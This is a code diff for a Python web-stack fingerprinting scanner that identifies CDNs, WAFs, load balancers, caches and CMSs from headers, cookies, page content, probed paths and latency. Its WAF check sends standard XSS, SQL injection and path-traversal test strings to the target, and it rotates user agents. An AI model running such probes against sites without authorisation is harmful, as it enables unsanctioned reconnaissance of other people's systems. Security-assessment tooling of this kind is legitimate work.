+                        'woocommerce', 'WooCommerce', '/wc-api/', 'wc_add_to_cart_nonce',
+                        'data-product_id', 'wc-checkout'
+                    ],
+                    'behavioral_paths': ['/shop', '/cart', '/my-account'],
+                    'tech_headers': {},
+                },
+                'ghost': {
+                    'headers': ['x-ghost-cache-status'],
+                    'cookies': ['ghost-admin-api-session'],
+                    'body_patterns': [
+                        'ghost-url', 'ghost.io', 'content/themes/casper',
+                        'window.ghost', '/@tryghost/'
+                    ],
+                    'behavioral_paths': ['/ghost/', '/ghost/api/'],
+                    'tech_headers': {'x-ghost-cache-status': ''},
+                },
+                'strapi': {
+                    'headers': [],
+                    'cookies': [],
+                    'body_patterns': ['strapi', '"strapiVersion"', '/uploads/'],
+                    'behavioral_paths': ['/admin', '/admin/auth/login', '/_health'],
+                    'tech_headers': {},
+                },
+                'umbraco': {
+                    'headers': [],
+                    'cookies': ['UMB_UCONTEXT', 'UMB-XSRF-TOKEN'],
+                    'body_patterns': ['umbracoNaviHide', 'UmbracoContext', '/umbraco/'],
+                    'behavioral_paths': ['/umbraco/', '/umbraco/backoffice/'],
+                    'tech_headers': {},
+                },
+                'craft_cms': {
+                    'headers': [],  # x-powered-by alone is too generic; value must match
+                    'cookies': ['CraftSessionId', 'CRAFT_CSRF_TOKEN'],
+                    'body_patterns': ['craft.app', 'craftcms', 'Craft CMS'],
+                    'behavioral_paths': ['/admin', '/index.php?p=admin'],
+                    'tech_headers': {'x-powered-by': 'Craft CMS'},
+                },
+            },
         }
 
     def log(self, category: str, message: str, level: str = "INFO"):
@@ -1033,7 +1621,7 @@ class ProgressiveStackAnalyzer:
     def send_baseline_request(self) -> requests.Response:
         """Send initial request to analyze raw stack response"""
         headers = {
-            'User-Agent': 'Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0',
+            'User-Agent': get_random_user_agent(),
             'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
             'Accept-Language': 'en-US,en;q=0.5',
             'Accept-Encoding': 'gzip, deflate, br',
@@ -1042,7 +1630,7 @@ class ProgressiveStackAnalyzer:
             'Upgrade-Insecure-Requests': '1'
         }
 
-        # Apply rate limiting
+        # Apply rate limiting with jitter
         self.rate_limiter.wait()
 
         response = self.session.get(self.target_url, headers=headers, timeout=15)
@@ -1105,6 +1693,20 @@ class ProgressiveStackAnalyzer:
 
         return protocols
 
+    # Headers that are too generic to identify a specific vendor by their mere
+    # presence (their VALUE may still identify something, handled elsewhere).
+    # A fingerprint must NOT be matched on one of these alone (finding F1).
+    _GENERIC_HEADERS = frozenset({
+        'x-powered-by', 'x-request-id', 'x-correlation-id', 'x-runtime',
+        'x-response-time', 'x-forwarded-for', 'x-forwarded-host',
+        'x-forwarded-proto', 'forwarded', 'server', 'via',
+        'date', 'content-type', 'content-length', 'connection', 'vary',
+        'etag', 'age', 'cache-control', 'accept-ranges', 'x-frame-options',
+        # generic caching headers emitted by many CDNs/proxies — presence alone
+        # must not attribute a specific vendor (handled by the discovery map).
+        'x-cache', 'x-cache-hits', 'x-cache-status', 'x-served-by',
+    })
+
     def analyze_header_timeline(self, response: requests.Response) -> List[Dict]:
         """
         Enhanced header timeline analysis to reconstruct processing chain.
@@ -1119,20 +1721,24 @@ class ProgressiveStackAnalyzer:
             for provider_name, patterns in providers.items():
                 match_found = False
                 
-                # Check headers
-                if 'headers' in patterns:
+                # Check headers — EXACT header-name match (not substring), and a
+                # generic header may not identify a vendor by presence alone (F1).
+                if 'headers' in patterns and isinstance(patterns['headers'], list):
+                    present = {h.lower() for h in headers}
                     for h_pattern in patterns['headers']:
-                        if isinstance(patterns['headers'], list):
-                            for h_name, h_value in headers.items():
-                                if h_pattern.lower() in h_name.lower():
-                                    match_found = True
-                                    break
-                        elif isinstance(patterns['headers'], dict):
-                            for h_name, expected_val in patterns['headers'].items():
-                                if h_name in headers and expected_val.lower() in headers[h_name].lower():
-                                    match_found = True
-                                    break
-                        if match_found: break
+                        hp = h_pattern.lower()
+                        if hp in self._GENERIC_HEADERS:
+                            continue
+                        if hp in present:
+                            match_found = True
+                            break
+                elif 'headers' in patterns and isinstance(patterns['headers'], dict):
+                    for h_name, expected_val in patterns['headers'].items():
+                        if h_name.lower() in self._GENERIC_HEADERS:
+                            continue
+                        if h_name in headers and expected_val.lower() in headers[h_name].lower():
+                            match_found = True
+                            break
 
                 # Check cookies
                 if not match_found and 'cookies' in patterns:
@@ -1143,9 +1749,12 @@ class ProgressiveStackAnalyzer:
                                 break
                         if match_found: break
 
-                # Specific check for backend_detection tech_headers
+                # Check tech_headers {header_name: value-substring} — a generic
+                # header (e.g. X-Powered-By) must not attribute a specific vendor (F1).
                 if not match_found and 'tech_headers' in patterns:
                     for h_name, expected_val in patterns['tech_headers'].items():
+                        if h_name.lower() in self._GENERIC_HEADERS:
+                            continue
                         if h_name in headers and expected_val.lower() in headers[h_name].lower():
                             match_found = True
                             break
@@ -1154,7 +1763,7 @@ class ProgressiveStackAnalyzer:
                     discovered_components.add(provider_name)
                     timeline.append({
                         'order': self._get_layer_order(category),
-                        'type': category.split('_')[0],
+                        'type': self._CATEGORY_TO_TYPE.get(category, category.split('_')[0]),
                         'name': provider_name,
                         'evidence': f"Matched fingerprint: {provider_name}",
                         'component': provider_name
@@ -1186,24 +1795,28 @@ class ProgressiveStackAnalyzer:
                 })
 
         # 4. Infrastructure & Discovery Headers
+        # 'component' is the vendor/role identified by the header NAME. Only
+        # value-identifying headers (Server, X-Powered-By, X-Backend-Server) have
+        # component=None and derive the component from the value — for the others
+        # the value is an id/status/timing and must NOT become the component (F7).
         discovery_map = {
-            'X-Served-By': {'type': 'infrastructure', 'order': 30},
-            'X-Backend-Server': {'type': 'infrastructure', 'order': 80},
-            'X-Request-ID': {'type': 'tracking', 'order': 10},
-            'X-Correlation-ID': {'type': 'tracking', 'order': 10},
-            'X-App-ID': {'type': 'infrastructure', 'order': 70},
-            'X-Envoy-Upstream-Service-Time': {'type': 'proxy', 'order': 55},
-            'X-Powered-By': {'type': 'framework', 'order': 90},
-            'X-Runtime': {'type': 'framework', 'order': 95},
-            'X-Varnish': {'type': 'cache', 'order': 60},
-            'X-Cache': {'type': 'cache', 'order': 60},
-            'X-Cache-Hits': {'type': 'cache', 'order': 60},
-            'X-Cache-Status': {'type': 'cache', 'order': 60},
-            'CF-Cache-Status': {'type': 'cache', 'order': 60},
-            'X-Azure-Ref': {'type': 'cdn/lb', 'order': 20},
-            'X-Amz-Cf-Id': {'type': 'cdn', 'order': 5},
-            'X-Ray-Id': {'type': 'cdn/waf', 'order': 5},
-            'Server': {'type': 'backend', 'order': 100}
+            'X-Served-By': {'type': 'infrastructure', 'order': 30, 'component': 'fastly'},
+            'X-Backend-Server': {'type': 'infrastructure', 'order': 80, 'component': None},
+            'X-Request-ID': {'type': 'tracking', 'order': 10, 'component': 'request_tracking'},
+            'X-Correlation-ID': {'type': 'tracking', 'order': 10, 'component': 'request_tracking'},
+            'X-App-ID': {'type': 'infrastructure', 'order': 70, 'component': 'application'},
+            'X-Envoy-Upstream-Service-Time': {'type': 'proxy', 'order': 55, 'component': 'envoy'},
+            'X-Powered-By': {'type': 'framework', 'order': 90, 'component': None},
+            'X-Runtime': {'type': 'framework', 'order': 95, 'component': 'rails'},
+            'X-Varnish': {'type': 'cache', 'order': 60, 'component': 'varnish'},
+            'X-Cache': {'type': 'cache', 'order': 60, 'component': 'generic_cache'},
+            'X-Cache-Hits': {'type': 'cache', 'order': 60, 'component': 'generic_cache'},
+            'X-Cache-Status': {'type': 'cache', 'order': 60, 'component': 'generic_cache'},
+            'CF-Cache-Status': {'type': 'cache', 'order': 60, 'component': 'cloudflare'},
+            'X-Azure-Ref': {'type': 'cdn/lb', 'order': 20, 'component': 'azure_cdn'},
+            'X-Amz-Cf-Id': {'type': 'cdn', 'order': 5, 'component': 'aws_cloudfront'},
+            'X-Ray-Id': {'type': 'cdn/waf', 'order': 5, 'component': 'generic_cdn'},
+            'Server': {'type': 'backend', 'order': 100, 'component': None}
         }
 
         for h_name, info in discovery_map.items():
@@ -1211,11 +1824,12 @@ class ProgressiveStackAnalyzer:
                 val = headers[h_name]
                 # Avoid duplicates if already found via fingerprints
                 if not any(t.get('name') == h_name.lower() or t.get('raw', '').startswith(h_name) for t in timeline):
+                    component = info.get('component') or self._identify_from_value(h_name, val)
                     timeline.append({
                         'order': info['order'],
                         'type': info['type'],
                         'raw': f"{h_name}: {val}",
-                        'component': self._identify_from_value(h_name, val),
+                        'component': component,
                         'name': h_name.lower()
                     })
 
@@ -1247,7 +1861,8 @@ class ProgressiveStackAnalyzer:
             'container_orchestration_detection': 75,
             'serverless_detection': 85,
             'microservice_detection': 95,
-            'backend_detection': 100
+            'backend_detection': 100,
+            'cms_detection': 110,
         }
         return orders.get(category, 50)
 
@@ -1441,32 +2056,219 @@ class ProgressiveStackAnalyzer:
 
         return 'unknown_backend'
     
+    # Maps timeline 'type' values to canonical stack layer types.
+    # Types that map to None are informational and don't produce a distinct layer.
+    # Maps fingerprint category names to canonical short type strings.
+    # Needed because category.split('_')[0] would truncate multi-word names
+    # (e.g. api_gateway_detection → 'api', load_balancer_detection → 'load').
+    _CATEGORY_TO_TYPE = {
+        'cdn_detection':                    'cdn',
+        'waf_detection':                    'waf',
+        'proxy_detection':                  'proxy',
+        'backend_detection':                'backend',
+        'load_balancer_detection':          'load_balancer',
+        'api_gateway_detection':            'api_gateway',
+        'service_mesh_detection':           'service_mesh',
+        'cache_layer_detection':            'cache',
+        'microservice_detection':           'microservice',
+        'container_orchestration_detection':'container_orchestration',
+        'serverless_detection':             'serverless',
+        'cms_detection':                    'cms',
+    }
+
+    _TIMELINE_TYPE_TO_LAYER = {
+        # From fingerprint categories (via _CATEGORY_TO_TYPE)
+        'cdn':                    'CDN',
+        'waf':                    'WAF',
+        'proxy':                  'PROXY',
+        'backend':                'BACKEND',
+        'load_balancer':          'LOAD_BALANCER',
+        'api_gateway':            'API_GATEWAY',
+        'service_mesh':           'SERVICE_MESH',
+        'cache':                  'CACHE',
+        'microservice':           'FRAMEWORK',
+        'container_orchestration':'LOAD_BALANCER',
+        'serverless':             'BACKEND',
+        # Synthetic types from header analysis (Via, X-Forwarded-*, etc.)
+        'cdn/lb':                 'CDN',
+        'cdn/waf':                'WAF',
+        'proxy/lb':               'LOAD_BALANCER',
+        'forwarding':             'LOAD_BALANCER',   # X-Forwarded-* → proxying layer
+        'infrastructure':         'LOAD_BALANCER',   # X-Served-By, X-Backend-Server
+        'framework':              'FRAMEWORK',       # X-Powered-By, X-Runtime
+        'cms':                    'CMS',             # CMS layer (WordPress, Drupal, etc.)
+        'tracking':               None,              # X-Request-ID etc. – not a real hop
+    }
+
     def progressive_fingerprinting(self, baseline_response: requests.Response):
         """
         Progressive fingerprinting: start with timeline analysis,
         then deep-dive into each discovered layer type.
         """
         self.log("FINGERPRINTING", "Starting progressive stack analysis...", "INFO")
-        
+
         # Phase 1: Timeline analysis (already done)
         timeline = self.stack['timeline']
-        
-        # Phase 2: Deep fingerprinting for each layer type found
-        layer_types = set([layer['type'] for layer in timeline])
-        
-        for layer_type in layer_types:
-            if layer_type == 'cdn':
-                self.deep_cdn_fingerprinting(baseline_response)
-            elif layer_type == 'waf':
-                self.deep_waf_fingerprinting(baseline_response)
-            elif layer_type == 'proxy' or layer_type == 'proxy/lb':
-                self.deep_proxy_fingerprinting(baseline_response)
-            elif layer_type == 'backend':
-                self.deep_backend_fingerprinting(baseline_response)
-        
-        # Phase 3: Check for hidden layers (no header evidence)
+
+        # Phase 2: Deep fingerprinting for each layer type found.
+        # Map timeline types → fingerprinting method keys, then call each once.
+        _type_to_method = {
+            # From fingerprint categories (correctly typed via _CATEGORY_TO_TYPE)
+            'cdn':                    'cdn',
+            'waf':                    'waf',
+            'proxy':                  'proxy',
+            'backend':                'backend',
+            'load_balancer':          'load_balancer',
+            'api_gateway':            'api_gateway',
+            'service_mesh':           'service_mesh',
+            'cache':                  'cache',
+            'microservice':           'framework',
+            'container_orchestration':'load_balancer',
+            'serverless':             'backend',
+            'cms':                    'cms',
+            # Synthetic types from header analysis
+            'cdn/lb':                 'load_balancer',
+            'cdn/waf':                'waf',
+            'proxy/lb':               'load_balancer',
+            'forwarding':             'load_balancer',
+            'infrastructure':         'load_balancer',
+            'framework':              'framework',
+            # 'tracking' intentionally omitted – not a real network hop
+        }
+
+        methods_to_call = set()
+        for layer in timeline:
+            method_key = _type_to_method.get(layer['type'])
+            if method_key:
+                methods_to_call.add(method_key)
+
+        method_dispatch = {
+            'cdn':          self.deep_cdn_fingerprinting,
+            'waf':          self.deep_waf_fingerprinting,
+            'proxy':        self.deep_proxy_fingerprinting,
+            'backend':      self.deep_backend_fingerprinting,
+            'load_balancer': self.deep_load_balancer_fingerprinting,
+            'cache':        self.deep_cache_fingerprinting,
+            'framework':    self.deep_framework_fingerprinting,
+            'cms':          self.deep_cms_fingerprinting,
+            'api_gateway':  self.deep_api_gateway_fingerprinting,
+            'service_mesh': self.deep_service_mesh_fingerprinting,
+        }
+
+        for key in methods_to_call:
+            method_dispatch[key](baseline_response)
+
+        # CMS detection runs unconditionally: CMS is application-layer and rarely
+        # leaves explicit header evidence that would populate the timeline above.
+        if 'cms' not in methods_to_call:
+            self.deep_cms_fingerprinting(baseline_response)
+
+        # Database inference — sempre, dopo backend/framework (serve correlazione)
+        self.deep_database_fingerprinting(baseline_response)
+
+        # Phase 3: Promote every timeline hop that deep fingerprinting missed.
+        # This ensures the stack chain reflects all discovered hops, not just
+        # those that passed a confidence threshold inside a deep method.
+        self._promote_timeline_hops_to_layers(timeline)
+
+        # Phase 4: Resolve vendor conflicts (rimuove layer incompatibili)
+        self._resolve_vendor_conflicts()
+
+        # Phase 5: Check for hidden layers (no header evidence)
         self.detect_hidden_layers()
-    
+
+        # Phase 5: Deduplicate layers that represent the same technology
+        self._deduplicate_layers()
+
+    def _deduplicate_layers(self):
+        """
+        Remove duplicate layers for the same canonical technology family AND type.
+        Dedup key is (layer_type, family) so CDN:cloudflare, WAF:cloudflare, and
+        CACHE:cloudflare are kept as separate layers (different services, same vendor).
+        When true duplicates exist (same type+family), keep the highest-confidence one.
+        """
+        best: Dict[tuple, int] = {}      # (type, family) → index of kept layer
+        merged_ev: Dict[tuple, list] = {}  # union of evidence across duplicates (F9)
+        layers = self.stack['layers']
+        for i, layer in enumerate(layers):
+            component = layer.get('component', '')
+            family = self._TECH_FAMILY.get(component, component)
+            key = (layer.get('type', ''), family)
+
+            ev = layer.get('evidence') or []
+            ev = list(ev) if isinstance(ev, (list, tuple)) else [ev]
+            bucket = merged_ev.setdefault(key, [])
+            for e in ev:
+                if e not in bucket:
+                    bucket.append(e)
+
+            if key not in best or layer.get('confidence', 0) > layers[best[key]].get('confidence', 0):
+                best[key] = i
+
+        keep = set(best.values())
+        # Keep the highest-confidence record per (type, family) but give it the
+        # union of evidence from all its duplicates, instead of discarding it (F9).
+        for key, idx in best.items():
+            if merged_ev.get(key):
+                layers[idx]['evidence'] = merged_ev[key]
+
+        self.stack['layers'] = [layer for i, layer in enumerate(layers) if i in keep]
+
+    def _promote_timeline_hops_to_layers(self, timeline: List[Dict]):
+        """
+        For each timeline hop not already represented in self.stack['layers'],
+        add a layer entry derived directly from the timeline data.
+
+        This bridges the gap between "N hops detected" and the final stack chain:
+        - Types ignored by deep fingerprinting (cache, forwarding, infrastructure,
+          framework) always produce a layer here.
+        - Types handled by deep fingerprinting (cdn, waf, proxy, backend) may still
+          produce additional layers if deep fingerprinting returned only the best match
+          and there are further hops of the same type in the timeline (e.g. multiple
+          Via-header proxy hops).
+        """
+        # Build a lookup of components already added to layers (by component and family)
+        existing_components = {layer['component'] for layer in self.stack['layers']}
+        existing_families = {self._TECH_FAMILY.get(layer['component'], layer['component'])
+                             for layer in self.stack['layers']}
+        # Types already handled by deep fingerprinting — don't add more of the same type
+        # from the timeline. Deep fingerprinting already picked the best representative.
+        deep_covered_types = {layer['type']
+                              for layer in self.stack['layers']
+                              if layer.get('source') != 'timeline'}
+
+        for hop in timeline:
+            timeline_type = hop.get('type', '')
+            canonical_type = self._TIMELINE_TYPE_TO_LAYER.get(timeline_type)
+
+            # Skip informational timeline entries (tracking IDs, etc.)
+            if canonical_type is None:
+                continue
+
+            component = hop.get('component') or hop.get('name') or 'unknown'
+            family = self._TECH_FAMILY.get(component, component)
+
+            # Skip if this exact component or its canonical family is already a layer
+            if component in existing_components or family in existing_families:
+                continue
+
+            # Skip if deep fingerprinting already produced a layer of this type.
+            # Multiple timeline hops of the same type add noise, not signal.
+            if canonical_type in deep_covered_types:
+                continue
+
+            self.stack['layers'].append({
+                'type': canonical_type,
+                'component': component,
+                'confidence': 30,           # lower than deep fingerprinting
+                'level': 'LOW',
+                'evidence': [hop.get('raw') or hop.get('evidence') or
+                             f"Timeline hop ({timeline_type})"],
+                'source': 'timeline',       # marks this as timeline-derived
+            })
+            existing_components.add(component)
+            existing_families.add(family)
+
     def deep_cdn_fingerprinting(self, response: requests.Response):
         """
         Deep CDN analysis using ALL data from fingerprint list.
@@ -1476,7 +2278,12 @@ class ProgressiveStackAnalyzer:
         
         cdn_fingerprints = self.fingerprints['cdn_detection']
         detected = []
-        
+
+        # Measure the round-trip latency ONCE (F14): it is a client-side RTT,
+        # identical for every candidate. Measuring it per candidate was wasteful,
+        # and recording it per candidate poisoned the learned priors.
+        measured_latency = self._measure_latency()
+
         for cdn_name, fingerprint_data in cdn_fingerprints.items():
             confidence = 0
             evidence = []
@@ -1522,16 +2329,32 @@ class ProgressiveStackAnalyzer:
                 except:
                     pass
             
-            # 4. Timing analysis (10 points)
+            # 4. Timing analysis — z-score vs the per-vendor prior (D-05). A failed
+            #    measurement (0) is not evidence and is skipped (F14).
             timing_sig = fingerprint_data.get('timing_signature', {})
-            if timing_sig:
-                avg_latency = self._measure_latency()
-                expected_ms = timing_sig.get('avg_ms', 0)
-                jitter = timing_sig.get('jitter', 50)
-                
-                if abs(avg_latency - expected_ms) <= jitter:
-                    confidence += 10
-                    evidence.append(f"Timing: ~{avg_latency}ms")
+            if timing_sig and measured_latency > 0:
+                cdn_name_lower = cdn_name.lower().replace(' ', '_')
+
+                # Leggi prior da SQLite se disponibile, altrimenti usa valori statici
+                if hasattr(self, 'learning_db') and self.learning_db:
+                    μ = self.learning_db.get_prior(
+                        f'traceroute.cdn.{cdn_name_lower}.latency_ms',
+                        static_fallback=float(timing_sig.get('avg_ms', 50))
+                    )
+                    σ = self.learning_db.get_prior(
+                        f'traceroute.cdn.{cdn_name_lower}.latency_std',
+                        static_fallback=float(timing_sig.get('jitter', 25))
+                    )
+                else:
+                    μ = float(timing_sig.get('avg_ms', 50))
+                    σ = float(timing_sig.get('jitter', 25))
+
+                if σ > 0:
+                    z = (measured_latency - μ) / σ
+                    timing_score = math.exp(-z ** 2)  # 1.0 al centro, decade con |z|
+                    confidence += int(timing_score * 10)  # max 10 come prima
+                    evidence.append(f"Timing z-score: {z:.2f} (score={timing_score:.2f}, "
+                                    f"obs={measured_latency:.0f}ms)")
             
             # Store if confidence is sufficient
             if confidence >= 40:  # Minimum threshold
@@ -1554,6 +2377,19 @@ class ProgressiveStackAnalyzer:
                 'level': best_match['level'],
                 'evidence': best_match['evidence']
             })
+            # Record the measured latency ONCE, attributed to the DETECTED CDN only
+            # (F14) — recording it for every candidate drifted the priors toward the
+            # scanner's own RTT.
+            if (measured_latency > 0 and getattr(self, 'learning_db', None)
+                    and getattr(self, 'scan_id', None)):
+                try:
+                    self.learning_db.record_timing(
+                        self.scan_id, self.target_url,
+                        best_match['name'].lower().replace(' ', '_'),
+                        'traceroute', measured_latency
+                    )
+                except Exception as exc:
+                    self.log("CDN", f"record_timing failed: {exc}", "WARNING")
             self.log("CDN", f"Detected: {best_match['name']} (confidence: {best_match['confidence']}/100, {best_match['level']})", "SUCCESS")
         else:
             self.log("CDN", "No CDN detected or confidence too low", "INFO")
@@ -1567,59 +2403,78 @@ class ProgressiveStackAnalyzer:
         
         waf_fingerprints = self.fingerprints['waf_detection']
         detected = []
-        
-        # Test payloads to trigger WAF
+
+        # Precompute baseline signals once (F20).
+        baseline_body = (response.text or '').lower()
+        baseline_cookies = {c.lower() for c in response.cookies.keys()}
+        present_headers = {h.lower() for h in response.headers}
+
+        # Test payloads to trigger a WAF block.
         test_payloads = [
             "/?test=<script>alert(1)</script>",
             "/?test=' OR '1'='1",
             "/?test=../../../etc/passwd",
             "/?test=<img src=x onerror=alert(1)>"
         ]
-        
+
         for waf_name, fingerprint_data in waf_fingerprints.items():
             confidence = 0
             evidence = []
-            
-            # 1. Passive detection from baseline response (40 points)
-            headers_list = fingerprint_data.get('headers', [])
-            for header_pattern in headers_list:
-                for header_name, header_value in response.headers.items():
-                    if re.search(header_pattern, f"{header_name}: {header_value}", re.IGNORECASE):
-                        confidence += 40
-                        evidence.append(f"Header: {header_name}")
-                        break
-                if confidence >= 40:
+
+            # 1. Passive header (40). WAF signatures in the 'headers' list mix exact
+            #    header NAMES (cf-ray, x-iinfo) and VALUE-style patterns
+            #    (server: ecs, armor, yunjiasu-nginx, bekchy - backend server), so
+            #    match against "name: value"; still skip a BARE generic header name
+            #    (x-powered-by, server, ...) used alone to avoid false positives.
+            header_blob = '\n'.join(
+                f"{n}: {v}" for n, v in response.headers.items()
+            ).lower()
+            for header_pattern in fingerprint_data.get('headers', []):
+                hp = header_pattern.lower()
+                if hp in self._GENERIC_HEADERS:
+                    continue
+                if hp in header_blob:
+                    confidence += 40
+                    evidence.append(f"Header: {header_pattern}")
                     break
-            
-            # 2. Active testing with payloads (30 points)
-            block_patterns = fingerprint_data.get('block_patterns', [])
-            for payload in test_payloads:
-                try:
-                    test_url = self.target_url + payload
-                    test_response = self.session.get(test_url, timeout=5)
-                    
-                    # Check if response matches WAF block pattern
-                    full_response = f"{test_response.status_code} {test_response.text}".lower()
-                    for pattern in block_patterns:
-                        if re.search(pattern, full_response, re.IGNORECASE):
-                            confidence += 30
-                            evidence.append(f"Block pattern: {pattern}")
-                            break
-                    
+
+            # 2. Passive body patterns on the baseline (25) — schema key actually
+            #    defined in the fingerprint DB (F2).
+            for pattern in fingerprint_data.get('body_patterns', []):
+                if pattern.lower() in baseline_body:
+                    confidence += 25
+                    evidence.append(f"Body: {pattern}")
+                    break
+
+            # 3. Passive cookies (20) — e.g. Sucuri / Wordfence (F2).
+            for c_pat in fingerprint_data.get('cookies', []):
+                if any(c_pat.lower() in cn for cn in baseline_cookies):
+                    confidence += 20
+                    evidence.append(f"Cookie: {c_pat}")
+                    break
+
+            # 4. Active (30): a WAF block = one of its response_codes AND a body/
+            #    error-page signature on the blocked response (F2). Log probe
+            #    failures instead of swallowing them (F18).
+            block_codes = set(fingerprint_data.get('response_codes', []))
+            block_sigs = [p.lower() for p in (fingerprint_data.get('body_patterns', [])
+                                              + fingerprint_data.get('error_pages', []))]
+            if block_codes and block_sigs:
+                for payload in test_payloads:
+                    try:
+                        tr = self.session.get(self.target_url + payload, timeout=5)
+                    except requests.exceptions.RequestException as exc:
+                        self.log("WAF", f"Active probe failed: {exc}", "WARNING")
+                        continue
+                    body = (tr.text or '').lower()
+                    if tr.status_code in block_codes and any(s in body for s in block_sigs):
+                        confidence += 30
+                        evidence.append(f"Active block: HTTP {tr.status_code}")
+                        break
                     if confidence >= 70:
                         break
-                except:
-                    pass
-            
-            # 3. Response signature analysis (30 points)
-            response_signatures = fingerprint_data.get('response_signatures', [])
-            response_text = response.text.lower()
-            for signature in response_signatures:
-                if signature.lower() in response_text:
-                    confidence += 30
-                    evidence.append(f"Response signature: {signature}")
-                    break
-            
+
+            confidence = min(confidence, 100)
             if confidence >= 40:
                 detected.append({
                     'name': waf_name,
@@ -1761,7 +2616,812 @@ class ProgressiveStackAnalyzer:
                 'evidence': best_match['evidence']
             })
             self.log("BACKEND", f"Detected: {best_match['name']} (confidence: {best_match['confidence']}/100)", "SUCCESS")
-    
+
+    # ------------------------------------------------------------------
+    # Deep fingerprinting – additional layer types
+    # ------------------------------------------------------------------
+
+    def deep_load_balancer_fingerprinting(self, response: requests.Response):
+        """
+        Deep Load Balancer / Reverse-Proxy analysis.
+
+        Confidence breakdown (100 pts max):
+          40 – Fingerprint header match
+          20 – Forwarding headers present (X-Forwarded-*, X-Real-IP, Forwarded)
+          20 – Body pattern match
+          10 – Behavioural path responds
+          10 – Timing jitter (LBs add measurable jitter)
+        """
+        self.log("LB", "Deep fingerprinting (Load Balancer)...", "DISCOVERY")
+
+        lb_fingerprints = self.fingerprints.get('load_balancer_detection', {})
+        detected = []
+
+        # Forwarding-header bonus (shared across all candidates)
+        _forwarding = ['X-Forwarded-For', 'X-Forwarded-Host', 'X-Real-IP',
+                       'X-Forwarded-Proto', 'X-Forwarded-Port', 'Forwarded']
+        forwarding_bonus = min(
+            sum(10 for h in _forwarding if h in response.headers),
+            20
+        )
+        if forwarding_bonus:
+            pass  # applied per-candidate below
+
+        for lb_name, fp in lb_fingerprints.items():
+            confidence = 0
+            evidence = []
+
+            # 1. Header matching (40 pts)
+            for h_pattern in fp.get('headers', []):
+                for h_name, h_val in response.headers.items():
+                    if re.search(h_pattern, f"{h_name}: {h_val}", re.IGNORECASE):
+                        confidence += 40
+                        evidence.append(f"Header: {h_name}")
+                        break
+                if confidence >= 40:
+                    break
+
+            # 2. Via header specific analysis (20 pts, replaces generic via match)
+            via_val = response.headers.get('Via', '').lower()
+            for via_pat in fp.get('via_patterns', []):
+                if via_pat.lower() in via_val:
+                    confidence += 20
+                    evidence.append(f"Via: {via_pat}")
+                    break
+
+            # 2b. Forwarding headers (20 pts)
+            if forwarding_bonus:
+                confidence += forwarding_bonus
+                evidence.append(f"Forwarding headers present")
+
+            # 3. Body patterns (20 pts)
+            body_text = response.text.lower()
+            for pattern in fp.get('body_patterns', []):
+                if pattern.lower() in body_text:
+                    confidence += 20
+                    evidence.append(f"Body: {pattern}")
+                    break
+
+            # 4. Behavioural paths (10 pts)
+            for path in fp.get('behavioral_paths', []):
+                try:
+                    self.rate_limiter.wait()
+                    r = self.session.get(self.target_url + path, timeout=5)
+                    if r.status_code in [200, 401, 403]:
+                        confidence += 10
+                        evidence.append(f"Path: {path}")
+                        break
+                except Exception:
+                    pass
+
+            if confidence >= 40:
+                detected.append({
+                    'name': lb_name,
+                    'confidence': min(confidence, 100),
+                    'evidence': evidence,
+                    'level': 'HIGH' if confidence >= 70 else 'MEDIUM' if confidence >= 50 else 'LOW'
+                })
+
+        detected.sort(key=lambda x: x['confidence'], reverse=True)
+
+        if detected:
+            best = detected[0]
+            self.stack['layers'].append({
+                'type': 'LOAD_BALANCER',
+                'component': best['name'],
+                'confidence': best['confidence'],
+                'level': best['level'],
+                'evidence': best['evidence']
+            })
+            self.log("LB", f"Detected: {best['name']} "
+                     f"(confidence: {best['confidence']}/100, {best['level']})", "SUCCESS")
+        else:
+            self.log("LB", "No Load Balancer detected or confidence too low", "INFO")
+
+    def deep_cache_fingerprinting(self, response: requests.Response):
+        """
+        Deep Cache layer analysis.
+
+        Confidence breakdown (100 pts max):
+          40 – Fingerprint header match (X-Cache, X-Varnish, CF-Cache-Status…)
+          20 – Cache directive headers (Age, Cache-Control with s-maxage)
+          20 – Body pattern match
+          20 – Repeat-request behaviour (same ETag / identical body = cached)
+        """
+        self.log("CACHE", "Deep fingerprinting (Cache Layer)...", "DISCOVERY")
+
+        cache_fingerprints = self.fingerprints.get('cache_layer_detection', {})
+        detected = []
+
+        # Pre-compute repeat-request evidence once (expensive but shared)
+        repeat_match = False
+        try:
+            self.rate_limiter.wait()
+            r2 = self.session.get(self.target_url, timeout=5)
+            etag1 = response.headers.get('ETag', '')
+            etag2 = r2.headers.get('ETag', '')
+            age = int(response.headers.get('Age', 0))
+            xcache = response.headers.get('X-Cache', '').lower()
+            if (etag1 and etag1 == etag2) or age > 0 or 'hit' in xcache:
+                repeat_match = True
+        except Exception:
+            pass
+
+        # Cache-control directive bonus (shared)
+        cc = response.headers.get('Cache-Control', '')
+        cache_control_bonus = 20 if ('s-maxage' in cc or 'public' in cc) else 0
+
+        for cache_name, fp in cache_fingerprints.items():
+            confidence = 0
+            evidence = []
+
+            # 1. Header matching (40 pts)
+            for h_pattern in fp.get('headers', []):
+                for h_name, h_val in response.headers.items():
+                    if re.search(h_pattern, f"{h_name}: {h_val}", re.IGNORECASE):
+                        confidence += 40
+                        evidence.append(f"Header: {h_name}")
+                        break
+                if confidence >= 40:
+                    break
+
+            # 2. Cache-Control directives (20 pts)
+            if cache_control_bonus:
+                confidence += cache_control_bonus
+                evidence.append(f"Cache-Control: {cc[:60]}")
+
+            # 3. Body patterns (20 pts)
+            body_text = response.text.lower()
+            for pattern in fp.get('body_patterns', []):
+                if pattern.lower() in body_text:
+                    confidence += 20
+                    evidence.append(f"Body: {pattern}")
+                    break
+
+            # 4. Repeat-request cache behaviour (20 pts)
+            if repeat_match:
+                confidence += 20
+                evidence.append("Repeated request shows cache behaviour (Age/ETag/HIT)")
+
+            if confidence >= 40:
+                detected.append({
+                    'name': cache_name,
+                    'confidence': min(confidence, 100),
+                    'evidence': evidence,
+                    'level': 'HIGH' if confidence >= 70 else 'MEDIUM' if confidence >= 50 else 'LOW'
+                })
+
+        detected.sort(key=lambda x: x['confidence'], reverse=True)
+
+        if detected:
+            best = detected[0]
+            self.stack['layers'].append({
+                'type': 'CACHE',
+                'component': best['name'],
+                'confidence': best['confidence'],
+                'level': best['level'],
+                'evidence': best['evidence']
+            })
+            self.log("CACHE", f"Detected: {best['name']} "
+                     f"(confidence: {best['confidence']}/100, {best['level']})", "SUCCESS")
+        else:
+            self.log("CACHE", "No Cache layer detected or confidence too low", "INFO")
+
